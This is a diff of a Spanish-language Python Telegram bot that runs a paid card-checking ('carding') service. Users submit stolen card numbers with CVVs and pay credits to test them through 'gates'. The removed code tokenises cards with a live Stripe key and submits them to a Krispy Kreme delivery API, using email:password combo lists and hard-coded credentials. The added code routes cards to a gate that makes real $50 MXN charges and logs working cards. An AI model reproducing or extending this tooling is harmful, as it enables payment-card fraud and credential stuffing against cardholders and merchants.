@@ -1,20 +1,16 @@
 #!/usr/bin/env python3
 from datetime import datetime
-import io
-import json
 import os
-from pathlib import Path
 import queue
 import random
 import re
 import sys
 import threading
 import time
-from typing import List
-import requests
 from telebot import apihelper, TeleBot
 from telebot.types import InlineKeyboardButton, InlineKeyboardMarkup
-import stripe_charged_gate as charged_gate
+
+from gates import procesar_gate_ecopil, procesar_gate_stripe_api
 
 # Activar reintentos automáticos en fallas de red de Telegram
 apihelper.RETRY_ON_ERROR = True
@@ -37,10 +33,37 @@ except ValueError:
 
 bot = TeleBot(TOKEN)
 
+# =========================================================
+# CONFIGURACIÓN DE LOS 2 GATES
+# =========================================================
+GATES_CONFIG = {
+    "stripe_api": {
+        "nombre": "CHECK_CCS (API STRIPE)",
+        "nombre_corto": "STRIPE API",
+        "costo_success": 4.0,
+        "costo_fail": 0.0,
+        "requiere_combo": True,
+        "sleep_cola_vacia": 1,
+        "descripcion_cargo": "Verificación de tarjeta aprobada ✅",
+        "descripcion_fallo": "Tarjeta rechazada ❌",
+    },
+    "ecopil": {
+        "nombre": "STRIPE CHARGED ($50 MXN)",
+        "nombre_corto": "STRIPE CHARGED",
+        "costo_success": 5.0,
+        "costo_fail": 0.5,
+        "requiere_combo": False,
+        "sleep_cola_vacia": 10,
+        "descripcion_cargo": "Se realizó un cargo exitoso de <b>$50 MXN</b> ✅",
+        "descripcion_fallo": "El cargo de <b>$50 MXN</b> no se pudo procesar ❌",
+    },
+}
+
 # Estado global del bot
 estado = {
     "en_progreso": False,
     "detener": False,
+    "gate_actual": "stripe_api",
     "total": 0,
     "procesados": 0,
     "exitosos": 0,
@@ -49,7 +72,7 @@ estado = {
     "lista_fallos": [],
     "usuario_actual": "Anónimo",
     "chat_id_actual": None,
-    "user_id_actual": None
+    "user_id_actual": None,
 }
 estado_lock = threading.Lock()
 cola_tareas = queue.Queue()
@@ -68,16 +91,19 @@ DATA_DIR = os.path.join(BASE_DIR, "data") if os.path.exists(os.path.join(BASE_DI
 os.makedirs(DATA_DIR, exist_ok=True)
 
 ARCHIVO_CLIENTES = os.path.join(DATA_DIR, "clientes.txt")
-
-# 👇 CORREGIDO: Ahora se guardan dentro de la carpeta /data del volumen persistente
 LIVES_FILE = os.path.join(DATA_DIR, "lives.txt")
 FAIL_FILE = os.path.join(DATA_DIR, "fail.txt")
 
 creditos_lock = threading.Lock()
+CREDITOS_INICIALES = 40.0  # 🎁 Créditos gratis para nuevos usuarios
 
-COSTO_SUCCESS = 4
-COSTO_FAIL = 0
-CREDITOS_INICIALES = 40  # 🎁 Créditos gratis para nuevos usuarios
+
+def formatear_saldo(valor):
+    """Formatea el saldo mostrando decimales solo si existen (ej. 39.5 o 40)."""
+    if valor is None:
+        return "0"
+    val_float = round(float(valor), 2)
+    return int(val_float) if val_float.is_integer() else val_float
 
 
 def notificar_propietario(mensaje):
@@ -101,11 +127,7 @@ def cargar_clientes():
             if len(partes) >= 3:
                 uid, uname, creds = partes[:3]
                 try:
-                    val = round(float(creds), 2)
-                    clientes[uid] = {
-                        "username": uname,
-                        "creditos": int(val) if val.is_integer() else val,
-                    }
+                    clientes[uid] = {"username": uname, "creditos": round(float(creds), 2)}
                 except ValueError:
                     pass
     return clientes
@@ -114,9 +136,8 @@ def cargar_clientes():
 def guardar_clientes(clientes):
     with open(ARCHIVO_CLIENTES, "w", encoding="utf-8") as f:
         for uid, data in clientes.items():
-            val = round(float(data["creditos"]), 2)
-            saldo_str = int(val) if val.is_integer() else val
-            f.write(f"{uid},{data['username']},{saldo_str}\n")
+            saldo_guardar = formatear_saldo(data["creditos"])
+            f.write(f"{uid},{data['username']},{saldo_guardar}\n")
 
 
 def obtener_saldo(user_id):
@@ -134,21 +155,21 @@ def registrar_usuario(user_id, username):
         clientes = cargar_clientes()
         user_str = str(user_id)
         clean_uname = (username or "anonimo").lstrip("@")
-        
+
         if user_str in clientes:
             if clientes[user_str]["username"] != clean_uname:
                 clientes[user_str]["username"] = clean_uname
                 guardar_clientes(clientes)
             return False, clientes[user_str]["creditos"]
-        
+
         clientes[user_str] = {"username": clean_uname, "creditos": CREDITOS_INICIALES}
         guardar_clientes(clientes)
 
         notificar_propietario(
-            f"👤 <b>NUEVO REGISTRO EN EL BOT (+40 CRÉDITOS)</b>\n"
+            f"👤 <b>NUEVO REGISTRO EN EL BOT (+{formatear_saldo(CREDITOS_INICIALES)} CRÉDITOS)</b>\n"
             f"• <b>Usuario:</b> @{clean_uname}\n"
             f"• <b>ID:</b> <code>{user_id}</code>\n"
-            f"• <b>Bono otorgado:</b> 40 créditos gratis"
+            f"• <b>Bono otorgado:</b> {formatear_saldo(CREDITOS_INICIALES)} créditos gratis"
         )
         return True, CREDITOS_INICIALES
 
@@ -158,7 +179,7 @@ def modificar_creditos_por_identificador(identificador, cantidad):
     with creditos_lock:
         clientes = cargar_clientes()
         id_buscado = str(identificador).strip().lstrip("@")
-        
+
         user_key = None
         if id_buscado in clientes:
             user_key = id_buscado
@@ -167,22 +188,22 @@ def modificar_creditos_por_identificador(identificador, cantidad):
                 if data["username"].lower() == id_buscado.lower():
                     user_key = uid
                     break
-        
+
         if not user_key:
             return False, "Usuario no encontrado en la base de datos."
-        
-        nuevo = round(float(clientes[user_key]["creditos"]) + float(cantidad), 2)
-        if nuevo < 0:
-            nuevo = 0.0
-        clientes[user_key]["creditos"] = int(nuevo) if nuevo.is_integer() else nuevo
-            
+
+        clientes[user_key]["creditos"] = round(clientes[user_key]["creditos"] + cantidad, 2)
+        if clientes[user_key]["creditos"] < 0:
+            clientes[user_key]["creditos"] = 0.0
+
         nuevo_saldo = clientes[user_key]["creditos"]
         guardar_clientes(clientes)
         return True, (user_key, clientes[user_key]["username"], nuevo_saldo)
 
 
-def cobrar_creditos_por_resultado(user_id, es_exito):
-    costo = COSTO_SUCCESS if es_exito else COSTO_FAIL
+def cobrar_creditos_por_resultado(user_id, es_exito, gate_id):
+    cfg = GATES_CONFIG[gate_id]
+    costo = cfg["costo_success"] if es_exito else cfg["costo_fail"]
     if costo == 0:
         return obtener_saldo(user_id) or 0, 0
 
@@ -190,8 +211,9 @@ def cobrar_creditos_por_resultado(user_id, es_exito):
         clientes = cargar_clientes()
         user_str = str(user_id)
         if user_str in clientes:
-            nuevo = round(max(0.0, float(clientes[user_str]["creditos"]) - float(costo)), 2)
-            clientes[user_str]["creditos"] = int(nuevo) if nuevo.is_integer() else nuevo
+            clientes[user_str]["creditos"] = round(
+                max(0.0, clientes[user_str]["creditos"] - costo), 2
+            )
             nuevo_saldo = clientes[user_str]["creditos"]
             guardar_clientes(clientes)
             return nuevo_saldo, costo
@@ -229,9 +251,9 @@ def notificar_usuarios_en_espera():
         for u_id in list(usuarios_espera_alerta):
             try:
                 bot.send_message(
-                    u_id, 
-                    "🔔 <b>¡El sistema ya está libre!</b> Ya puedes enviar tu nuevo lote de tarjetas.", 
-                    parse_mode="HTML"
+                    u_id,
+                    "🔔 <b>¡El sistema ya está libre!</b> Ya puedes enviar tu nuevo lote de tarjetas.",
+                    parse_mode="HTML",
                 )
             except Exception:
                 pass
@@ -240,15 +262,16 @@ def notificar_usuarios_en_espera():
 
 def obtener_menu_principal():
     markup = InlineKeyboardMarkup()
-    btn_check = InlineKeyboardButton("⚡ CHECK_CCS (API STRIPE)", callback_data="btn_check_ccs")
-    btn_charged = InlineKeyboardButton("💳 STRIPE CHARGED ($50 MXN)", callback_data="btn_stripe_charged")
+    btn_gate1 = InlineKeyboardButton("⚡ CHECK_CCS (API STRIPE)", callback_data="btn_gate_stripe_api")
+    btn_gate2 = InlineKeyboardButton("💳 STRIPE CHARGED ($50 MXN)", callback_data="btn_gate_ecopil")
     btn_saldo = InlineKeyboardButton("💰 Mis Créditos", callback_data="btn_saldo")
     btn_instrucciones = InlineKeyboardButton("📖 Instrucciones", callback_data="btn_instrucciones")
     btn_formato = InlineKeyboardButton("📌 Formato Correcto", url="https://t.me/filtro_carbon_bot")
     btn_comprar = InlineKeyboardButton("🛒 Comprar", url="https://t.me/Juanper33z")
     btn_grupo = InlineKeyboardButton("📢 Mi Grupo", url="https://t.me/+kIN_CgyaWP5lZDUx")
 
-    markup.row(btn_check, btn_charged)
+    markup.row(btn_gate1)
+    markup.row(btn_gate2)
     markup.row(btn_saldo, btn_instrucciones)
     markup.row(btn_formato, btn_comprar)
     markup.row(btn_grupo)
@@ -256,9 +279,10 @@ def obtener_menu_principal():
 
 
 def generar_resumen_proceso(user_id=None):
-    saldo_actual = obtener_saldo(user_id) if user_id else "N/A"
+    saldo_actual = formatear_saldo(obtener_saldo(user_id)) if user_id else "N/A"
+    gate_cfg = GATES_CONFIG.get(estado["gate_actual"], GATES_CONFIG["stripe_api"])
     resumen = (
-        "📊 <b>RESUMEN DEL PROCESO</b>\n"
+        f"📊 <b>RESUMEN DEL PROCESO — {gate_cfg['nombre_corto']}</b>\n"
         "─────────────────────────\n"
         f"<b>Total procesadas:</b> {estado['procesados']}/{estado['total']}\n"
         f"✅ <b>SUCCESS:</b> {estado['exitosos']}\n"
@@ -271,9 +295,10 @@ def generar_resumen_proceso(user_id=None):
 
 
 def generar_informe_propietario():
-    saldo_usuario = obtener_saldo(estado["user_id_actual"]) if estado["user_id_actual"] else "N/A"
-    
-    informe = f"🏁 <b>REPORTES Y RESULTADOS DE LOTE</b>\n"
+    saldo_usuario = formatear_saldo(obtener_saldo(estado["user_id_actual"])) if estado["user_id_actual"] else "N/A"
+    gate_cfg = GATES_CONFIG.get(estado["gate_actual"], GATES_CONFIG["stripe_api"])
+
+    informe = f"🏁 <b>REPORTES Y RESULTADOS DE LOTE — {gate_cfg['nombre_corto']}</b>\n"
     informe += f"👤 <b>Usuario:</b> @{estado['usuario_actual']} (<code>{estado['user_id_actual']}</code>)\n"
     informe += f"💰 <b>Saldo restante:</b> {saldo_usuario} cr.\n"
     informe += f"📊 <b>Totales:</b> {estado['procesados']}/{estado['total']} (✅ {estado['exitosos']} | ❌ {estado['fallidos']})\n\n"
@@ -297,16 +322,20 @@ def generar_informe_propietario():
     return informe
 
 
-def solicitar_datos_ccs(chat_id, user_id):
+def solicitar_datos_ccs(chat_id, user_id, gate_id):
     saldo = obtener_saldo(user_id)
     if saldo is None:
         bot.send_message(chat_id, "❌ No estás registrado. Escribe /start primero.")
         return
 
-    if saldo < COSTO_SUCCESS:
+    cfg = GATES_CONFIG[gate_id]
+    minimo_necesario = max(cfg["costo_success"], cfg["costo_fail"])
+
+    if saldo < minimo_necesario:
         bot.send_message(
             chat_id,
-            f"⛔ <b>Saldo insuficiente para iniciar:</b> Tienes <b>{saldo} créditos</b> y necesitas al menos <b>{COSTO_SUCCESS} créditos</b> para procesar.",
+            f"⛔ <b>Saldo insuficiente para iniciar en {cfg['nombre_corto']}:</b> "
+            f"Tienes <b>{formatear_saldo(saldo)} créditos</b> y necesitas al menos <b>{formatear_saldo(minimo_necesario)} créditos</b> para procesar.",
             parse_mode="HTML",
         )
         return
@@ -322,133 +351,17 @@ def solicitar_datos_ccs(chat_id, user_id):
             )
             return
 
+    costo_fail_txt = "GRATIS" if cfg["costo_fail"] == 0 else f"{formatear_saldo(cfg['costo_fail'])} créditos"
     msg = bot.send_message(
         chat_id,
-        f"📋 <b>Gate Stripe API Active</b>\n"
-        f"💳 <b>Saldo disponible: {saldo} créditos</b>\n"
-        f"<i>(Costo: {COSTO_SUCCESS} créditos por SUCCESS | Fails totalmente GRATIS)</i>\n\n"
+        f"📋 <b>Gate {cfg['nombre']} Activo</b>\n"
+        f"💳 <b>Saldo disponible: {formatear_saldo(saldo)} créditos</b>\n"
+        f"<i>(Costo: {formatear_saldo(cfg['costo_success'])} créditos por SUCCESS | Fails: {costo_fail_txt})</i>\n\n"
         "Envía tus tarjetas en formato <code>CC|MM|AAAA|CVV</code> o sube un archivo <code>.txt</code>:\n"
         "<i>(Si tu lista está desordenada, puedes formatearla con @filtro_carbon_bot)</i>",
         parse_mode="HTML",
     )
-    bot.register_next_step_handler(msg, recibir_datos_lote)
-
-
-def procesar_tarjeta_api(correo, password, linea_cc):
-    try:
-        cc_partes = linea_cc.split("|")
-        cc = cc_partes[0]
-        mm = cc_partes[1]
-        yyyy = cc_partes[2]
-        ccv = cc_partes[3]
-    except IndexError:
-        return False, "Formato incorrecto en la línea de tarjeta"
-
-    ultimos_4 = cc[-4:]
-    timestamp_str = datetime.now().strftime("%Y-%m-%dT%H:%M:%S")
-
-    signature = "536d78c71f0010d53a48beb0d6935c47"
-    credential_pwd = (
-        "JN84D5Gvhn946voUKVivpiPKZKjpvK0qPSVo/A285gNDM+OuHRnV/+"
-        "HyiRIQGmy67lleTpPG7M35VJe15FLrZA=="
-    )
-
-    session = requests.Session()
-
-    stripe_url = "https://api.stripe.com/v1/tokens"
-    stripe_headers = {
-        "Host": "api.stripe.com",
-        "Content-Type": "application/x-www-form-urlencoded",
-        "Accept-Encoding": "gzip, deflate, br",
-        "Stripe-Version": "2020-08-27",
-        "User-Agent": "KrispyKreme/1 CFNetwork/3826.500.111.2.2 Darwin/24.4.0",
-        "Connection": "keep-alive",
-        "Accept": "*/*",
-        "Accept-Language": "es-MX,es-419;q=0.9,es;q=0.8",
-        "X-Stripe-User-Agent": '{"type":"iPad11,6","os_version":"18.4","bindings_version":"24.14.0","vendor_identifier":"3B576E16-E88C-4CBC-A3A0-E0490F33025C","lang":"objective-c","model":"iPad"}',
-        "Authorization": "Bearer pk_live_51OjVj8FXiwuOsp7TTDvOZMPwEf81Jf8vmLt0pj9Mip3RcjHQIMyV4FIV9UKdIKY9WBY0GiFd1Oo2NY4Dpd0L3VrR00XBj375RZ",
-    }
-    stripe_payload = f"card[cvc]={ccv}&card[exp_month]={mm}&card[exp_year]={yyyy}&card[name]=Juan%20Perez&card[number]={cc}&payment_user_agent=stripe-ios/24.14.0%3B%20variant.payments-ui%3B%20STPPaymentCardTextField"
-
-    try:
-        resp_stripe = session.post(stripe_url, headers=stripe_headers, data=stripe_payload, timeout=15)
-        stripe_json = resp_stripe.json()
-        card_token_id = stripe_json.get("id")
-        if not card_token_id:
-            error_msg = stripe_json.get("error", {}).get("message", "Error al generar token en Stripe")
-            return False, error_msg
-    except Exception as e:
-        return False, f"Excepción en Stripe: {e}"
-
-    krispy_url = "https://krispykreme.adomicil.io/Payment/Card/Add"
-    krispy_payload = {
-        "Data": {
-            "Card": {
-                "CardIsCredit": True,
-                "CardNoExt": "",
-                "CardStreet": "",
-                "CardExpirationYear": yyyy,
-                "DeviceId": card_token_id,
-                "CardLast4": ultimos_4,
-                "CardExpirationMonth": mm,
-                "CardPhone": "2481709250",
-                "CardNoInt": "",
-                "CardZipCode": "",
-                "CardEmail": correo,
-                "CardNeighborhood": "",
-                "CardToken": card_token_id,
-                "CardMunicipality": "",
-                "CardBankName": "Jpmorgan Chase Bank N.A.",
-                "CardBrand": "visa",
-                "CardHolderName": "Juan Perez",
-                "Cardcvv": ccv,
-            }
-        },
-        "Auth": {
-            "CredentialPlatform": "mail",
-            "Signature": signature,
-            "CredentialData": correo,
-            "CredentialPwd": credential_pwd,
-            "Timestamp": timestamp_str,
-            "CredentialLogin": correo,
-        },
-    }
-    krispy_headers = {
-        "Host": "krispykreme.adomicil.io",
-        "Content-Type": "application/json; charset=UTF-8",
-        "x-language": "es",
-        "Connection": "keep-alive",
-        "Accept": "*/*",
-        "Accept-Language": "es-MX,es-419;q=0.9,es;q=0.8",
-        "User-Agent": "KrispyKreme/1 CFNetwork/3826.500.111.2.2 Darwin/24.4.0",
-    }
-
-    try:
-        resp_krispy = session.post(
-            krispy_url,
-            headers=krispy_headers,
-            data=json.dumps(krispy_payload),
-            timeout=15,
-        )
-        krispy_json = resp_krispy.json()
-        response_data = krispy_json.get("Response", {})
-        return_code = response_data.get("ReturnCode", 500)
-        return_message = response_data.get("ReturnMessage", "Desconocido")
-
-        if return_code == 200 or "exito" in return_message.lower():
-            with open(LIVES_FILE, "a", encoding="utf-8") as f:
-                f.write(f"{linea_cc} | {return_message}\n")
-            return True, return_message
-        else:
-            with open(FAIL_FILE, "a", encoding="utf-8") as f:
-                f.write(f"{linea_cc} | {return_message}\n")
-            return False, return_message
-
-    except Exception as e:
-        err_msg = f"Error en Krispy Kreme: {e}"
-        with open(FAIL_FILE, "a", encoding="utf-8") as f:
-            f.write(f"{linea_cc} | {err_msg}\n")
-        return False, err_msg
+    bot.register_next_step_handler(msg, lambda m: recibir_datos_lote(m, gate_id))
 
 
 def worker_principal():
@@ -466,25 +379,40 @@ def worker_principal():
             chat_id = tarea.get("chat_id")
             user_id = tarea.get("user_id")
             linea_cc = tarea.get("linea_cc")
-            correo = tarea.get("correo")
-            password = tarea.get("password")
+            gate_id = tarea.get("gate_id", "stripe_api")
+            cfg = GATES_CONFIG[gate_id]
 
             if user_id:
                 saldo_actual = obtener_saldo(user_id)
-                if saldo_actual is None or saldo_actual < COSTO_SUCCESS:
+                minimo_req = max(cfg["costo_success"], cfg["costo_fail"])
+                if saldo_actual is None or saldo_actual < minimo_req:
                     with estado_lock:
                         estado["en_progreso"] = False
                     bot.send_message(
-                        chat_id, 
-                        f"⛔ <b>Proceso detenido:</b> Tu saldo actual es de <b>{saldo_actual} créditos</b> y necesitas al menos <b>{COSTO_SUCCESS} créditos</b> para continuar procesando.", 
-                        parse_mode="HTML"
+                        chat_id,
+                        f"⛔ <b>Proceso detenido:</b> Tu saldo actual es de <b>{formatear_saldo(saldo_actual)} créditos</b> "
+                        f"y necesitas al menos <b>{formatear_saldo(minimo_req)} créditos</b> para continuar procesando.",
+                        parse_mode="HTML",
                     )
-                    break
+                    while not cola_tareas.empty():
+                        try:
+                            cola_tareas.get_nowait()
+                            cola_tareas.task_done()
+                        except queue.Empty:
+                            break
+                    continue
 
-            exito, mensaje_resultado = procesar_tarjeta_api(correo, password, linea_cc)
+            if gate_id == "ecopil":
+                exito, mensaje_resultado = procesar_gate_ecopil(linea_cc, LIVES_FILE, FAIL_FILE)
+            else:
+                correo = tarea.get("correo")
+                password = tarea.get("password")
+                exito, mensaje_resultado = procesar_gate_stripe_api(
+                    correo, password, linea_cc, LIVES_FILE, FAIL_FILE
+                )
 
             if user_id:
-                cobrar_creditos_por_resultado(user_id, exito)
+                cobrar_creditos_por_resultado(user_id, exito, gate_id)
 
             with estado_lock:
                 estado["procesados"] += 1
@@ -495,8 +423,7 @@ def worker_principal():
                     estado["fallidos"] += 1
                     estado["lista_fallos"].append({"cc": linea_cc, "msg": mensaje_resultado})
 
-            # Notificación en tiempo real para el cliente (tanto Success como Fail)
-            notificar_resultado_telegram(chat_id, exito, linea_cc, mensaje_resultado)
+            notificar_resultado_telegram(chat_id, exito, linea_cc, mensaje_resultado, gate_id)
 
             with estado_lock:
                 if estado["procesados"] >= estado["total"] or estado["detener"]:
@@ -504,9 +431,9 @@ def worker_principal():
                     if estado["procesados"] >= estado["total"]:
                         resumen_final = generar_resumen_proceso(user_id)
                         bot.send_message(
-                            chat_id, 
-                            "🏁 <b>¡Proceso completado con éxito!</b>\n\n" + resumen_final, 
-                            parse_mode="HTML"
+                            chat_id,
+                            "🏁 <b>¡Proceso completado con éxito!</b>\n\n" + resumen_final,
+                            parse_mode="HTML",
                         )
                         notificar_propietario(generar_informe_propietario())
                         notificar_usuarios_en_espera()
@@ -515,25 +442,60 @@ def worker_principal():
             print(f"Error en worker HTTP: {e}")
         finally:
             cola_tareas.task_done()
-        
+
         time.sleep(1)
 
 
-def notificar_resultado_telegram(chat_id, exito, linea_cc, mensaje_detectado):
+def notificar_resultado_telegram(chat_id, exito, linea_cc, mensaje_detectado, gate_id):
     if not chat_id:
         return
-    status_texto = "SUCCESS✅" if exito else "FAIL❌"
-    mensaje = f"STATUS: {status_texto}\n💳 <code>{linea_cc}</code>\n💬 <b>Mensaje:</b> <i>{mensaje_detectado[:100]}</i>"
+    cfg = GATES_CONFIG[gate_id]
+
+    if gate_id == "ecopil":
+        if exito:
+            mensaje = (
+                f"⚡ <b>GATE: {cfg['nombre_corto']}</b>\n"
+                f"━━━━━━━━━━━━━━━━━━━━━━\n"
+                f"STATUS: <b>SUCCESS✅</b>\n"
+                f"💳 <code>{linea_cc}</code>\n"
+                f"💬 <b>Mensaje:</b> <i>{mensaje_detectado[:100]}</i>\n"
+                f"💵 <b>Cargo:</b> {cfg['descripcion_cargo']}\n"
+                f"💎 <b>Costo:</b> -{formatear_saldo(cfg['costo_success'])} créditos\n"
+                f"━━━━━━━━━━━━━━━━━━━━━━\n"
+                f"👑 <b>Creador:</b> @juanper33z"
+            )
+        else:
+            mensaje = (
+                f"⚡ <b>GATE: {cfg['nombre_corto']}</b>\n"
+                f"━━━━━━━━━━━━━━━━━━━━━━\n"
+                f"STATUS: <b>FAIL❌</b>\n"
+                f"💳 <code>{linea_cc}</code>\n"
+                f"💬 <b>Mensaje:</b> <i>{mensaje_detectado[:100]}</i>\n"
+                f"🚫 <b>Estado de cargo:</b> {cfg['descripcion_fallo']}\n"
+                f"💎 <b>Costo:</b> -{formatear_saldo(cfg['costo_fail'])} créditos\n"
+                f"━━━━━━━━━━━━━━━━━━━━━━\n"
+                f"👑 <b>Propietario:</b> @juanper33z"
+            )
+    else:
+        status_texto = "SUCCESS✅" if exito else "FAIL❌"
+        mensaje = (
+            f"⚡ <b>GATE: {cfg['nombre_corto']}</b>\n"
+            f"STATUS: {status_texto}\n"
+            f"💳 <code>{linea_cc}</code>\n"
+            f"💬 <b>Mensaje:</b> <i>{mensaje_detectado[:100]}</i>"
+        )
+
     try:
         bot.send_message(chat_id, mensaje, parse_mode="HTML")
     except Exception:
         pass
 
 
-def recibir_datos_lote(message):
+def recibir_datos_lote(message, gate_id):
     chat_id = message.chat.id
     user_id = message.from_user.id
     username = message.from_user.username or "Anonimo"
+    cfg = GATES_CONFIG[gate_id]
     texto_entrada = ""
 
     if message.document:
@@ -545,6 +507,8 @@ def recibir_datos_lote(message):
             bot.send_message(chat_id, f"❌ Error al leer el archivo: {e}")
             return
     elif message.text:
+        if message.text.startswith("/"):
+            return
         texto_entrada = message.text
 
     if not texto_entrada.strip():
@@ -582,26 +546,28 @@ def recibir_datos_lote(message):
 
     if not tarjetas_validas:
         bot.send_message(
-            chat_id, 
+            chat_id,
             "⛔ Ninguna tarjeta válida para procesar.\n\n"
             "💡 Si tienes un texto sin formato, usa @filtro_carbon_bot para ordenarlos.",
-            parse_mode="HTML"
+            parse_mode="HTML",
         )
         return
 
-    combos_path = os.path.join(BASE_DIR, "COMBO.txt")
-    if not os.path.exists(combos_path):
-        bot.send_message(chat_id, "❌ No se encontró el archivo `combo.txt` en el servidor.")
-        return
-    
-    with open(combos_path, "r", encoding="utf-8") as f:
-        combos = [l.strip() for l in f if ":" in l and l.strip()]
+    combos = []
+    if cfg["requiere_combo"]:
+        combos_path = os.path.join(BASE_DIR, "COMBO.txt")
+        if not os.path.exists(combos_path):
+            bot.send_message(chat_id, "❌ No se encontró el archivo <code>COMBO.txt</code> en el servidor.", parse_mode="HTML")
+            return
 
-    if not combos:
-        bot.send_message(chat_id, "❌ El archivo `combo.txt` está vacío.")
-        return
+        with open(combos_path, "r", encoding="utf-8") as f:
+            combos = [l.strip() for l in f if ":" in l and l.strip()]
 
-    # 👇 LIMPIAR LA COLA DE TAREAS ANTES DE INSERTAR NUEVAS (Evita que se repitan procesos viejos)
+        if not combos:
+            bot.send_message(chat_id, "❌ El archivo <code>COMBO.txt</code> está vacío.", parse_mode="HTML")
+            return
+
+    # Limpiar la cola antes de insertar nuevas tareas
     while not cola_tareas.empty():
         try:
             cola_tareas.get_nowait()
@@ -612,6 +578,7 @@ def recibir_datos_lote(message):
     with estado_lock:
         estado["en_progreso"] = True
         estado["detener"] = False
+        estado["gate_actual"] = gate_id
         estado["total"] = len(tarjetas_validas)
         estado["procesados"] = 0
         estado["exitosos"] = 0
@@ -626,28 +593,31 @@ def recibir_datos_lote(message):
     contador_expiradas += len([r for r in tarjetas_rechazadas if r[1] == "EXPIRADA"])
 
     for linea_cc in tarjetas_validas:
-        linea_combo = random.choice(combos)
-        try:
-            correo, password = linea_combo.split(":", 1)
-        except ValueError:
-            continue
-
-        cola_tareas.put({
+        tarea = {
+            "gate_id": gate_id,
             "linea_cc": linea_cc,
-            "correo": correo.strip(),
-            "password": password.strip(),
             "chat_id": chat_id,
-            "user_id": user_id
-        })
+            "user_id": user_id,
+        }
+        if cfg["requiere_combo"]:
+            linea_combo = random.choice(combos)
+            try:
+                correo, password = linea_combo.split(":", 1)
+                tarea["correo"] = correo.strip()
+                tarea["password"] = password.strip()
+            except ValueError:
+                continue
+
+        cola_tareas.put(tarea)
 
     bot.send_message(
         chat_id,
-        f"🚀 <b>Lote aceptado:</b> {len(tarjetas_validas)} tarjetas en cola (Stripe Gate API).",
-        parse_mode="HTML"
+        f"🚀 <b>Lote aceptado:</b> {len(tarjetas_validas)} tarjetas en cola (<b>{cfg['nombre']}</b>).",
+        parse_mode="HTML",
     )
 
     notificar_propietario(
-        f"🚀 <b>NUEVO CHEQUEO INICIADO</b>\n"
+        f"🚀 <b>NUEVO CHEQUEO INICIADO ({cfg['nombre_corto']})</b>\n"
         f"• <b>Usuario:</b> @{username} (<code>{user_id}</code>)\n"
         f"• <b>Total de CCs:</b> {len(tarjetas_validas)}"
     )
@@ -661,8 +631,12 @@ def cmd_start(message):
 
     msg = f"👋 ¡Hola {message.from_user.first_name}!\n\n"
     if creado:
-        msg += f"🎉 <b>¡Bienvenido! Se te han otorgado {CREDITOS_INICIALES} créditos gratis</b> por registrarte.\n\n"
-    msg += f"💰 *Tus créditos actuales:* {saldo}\n\nUsa el menú para navegar."
+        msg += f"🎉 <b>¡Bienvenido! Se te han otorgado {formatear_saldo(CREDITOS_INICIALES)} créditos gratis</b> por registrarte.\n\n"
+    msg += (
+        f"💰 <b>Tus créditos actuales:</b> <code>{formatear_saldo(saldo)}</code>\n"
+        f"⚡ <b>Gates disponibles:</b> 2 activos\n\n"
+        "Selecciona un gate o una opción del menú:"
+    )
     bot.send_message(message.chat.id, msg, parse_mode="HTML", reply_markup=obtener_menu_principal())
 
 
@@ -680,7 +654,7 @@ def cmd_mi_perfil(message):
         f"• <b>Nombre:</b> {message.from_user.first_name}\n"
         f"• <b>Username:</b> @{uname}\n"
         f"• <b>ID de Telegram:</b> <code>{uid}</code>\n"
-        f"• <b>Créditos disponibles:</b> <b>{saldo}</b> 💰"
+        f"• <b>Créditos disponibles:</b> <b>{formatear_saldo(saldo)}</b> 💰"
     )
     bot.send_message(message.chat.id, texto, parse_mode="HTML")
 
@@ -700,7 +674,7 @@ def cmd_gestion_creditos(message):
             "• <code>/creditos ID_o_Username +20</code> (para sumar)\n"
             "• <code>/creditos ID_o_Username -10</code> (para restar)\n"
             "• <code>/creditos ID_o_Username 50</code> (establece/suma directa)",
-            parse_mode="HTML"
+            parse_mode="HTML",
         )
         return
 
@@ -715,7 +689,7 @@ def cmd_gestion_creditos(message):
         else:
             cantidad = float(param_cant)
     except ValueError:
-        bot.send_message(message.chat.id, "❌ Cantidad inválida. Debe ser un número entero (ej: <code>+20</code> o <code>-10</code>).", parse_mode="HTML")
+        bot.send_message(message.chat.id, "❌ Cantidad inválida. Debe ser un número (ej: <code>+20</code> o <code>-10</code>).", parse_mode="HTML")
         return
 
     exito, resultado = modificar_creditos_por_identificador(identificador, cantidad)
@@ -724,7 +698,7 @@ def cmd_gestion_creditos(message):
         return
 
     uid_afectado, uname_afectado, nuevo_saldo = resultado
-    cant_fmt = int(cantidad) if float(cantidad).is_integer() else round(float(cantidad), 2)
+    cant_fmt = formatear_saldo(cantidad)
     signo_str = f"+{cant_fmt}" if cantidad >= 0 else str(cant_fmt)
 
     bot.send_message(
@@ -733,8 +707,8 @@ def cmd_gestion_creditos(message):
         f"• <b>Usuario:</b> @{uname_afectado}\n"
         f"• <b>ID:</b> <code>{uid_afectado}</code>\n"
         f"• <b>Modificación:</b> <code>{signo_str}</code> créditos\n"
-        f"• <b>Nuevo saldo total:</b> <b>{nuevo_saldo}</b> créditos",
-        parse_mode="HTML"
+        f"• <b>Nuevo saldo total:</b> <b>{formatear_saldo(nuevo_saldo)}</b> créditos",
+        parse_mode="HTML",
     )
 
     try:
@@ -742,8 +716,8 @@ def cmd_gestion_creditos(message):
             int(uid_afectado),
             f"🔔 <b>¡El administrador ha actualizado tus créditos!</b>\n\n"
             f"• <b>Cambio:</b> <code>{signo_str}</code> créditos\n"
-            f"• <b>Tu nuevo saldo:</b> <b>{nuevo_saldo}</b> créditos",
-            parse_mode="HTML"
+            f"• <b>Tu nuevo saldo:</b> <b>{formatear_saldo(nuevo_saldo)}</b> créditos",
+            parse_mode="HTML",
         )
     except Exception:
         pass
@@ -769,7 +743,7 @@ def cmd_anuncio(message):
             "⚠️ <b>Uso correcto:</b>\n"
             "• <code>/anuncio Tu mensaje aquí</code>\n"
             "• O responde a un mensaje con <code>/anuncio</code>",
-            parse_mode="HTML"
+            parse_mode="HTML",
         )
         return
 
@@ -780,7 +754,7 @@ def cmd_anuncio(message):
 
     enviados = 0
     fallidos = 0
-    
+
     msg_estado = bot.send_message(message.chat.id, "📢 <b>Enviando anuncio masivo...</b>", parse_mode="HTML")
 
     for uid in list(clientes.keys()):
@@ -788,7 +762,7 @@ def cmd_anuncio(message):
             bot.send_message(
                 int(uid),
                 f"📢 <b>ANUNCIO DEL ADMINISTRADOR</b>\n\n{texto_anuncio}",
-                parse_mode="HTML"
+                parse_mode="HTML",
             )
             enviados += 1
             time.sleep(0.05)
@@ -802,29 +776,14 @@ def cmd_anuncio(message):
         f"• <b>Total en BD:</b> {len(clientes)}",
         chat_id=message.chat.id,
         message_id=msg_estado.message_id,
-        parse_mode="HTML"
+        parse_mode="HTML",
     )
 
 
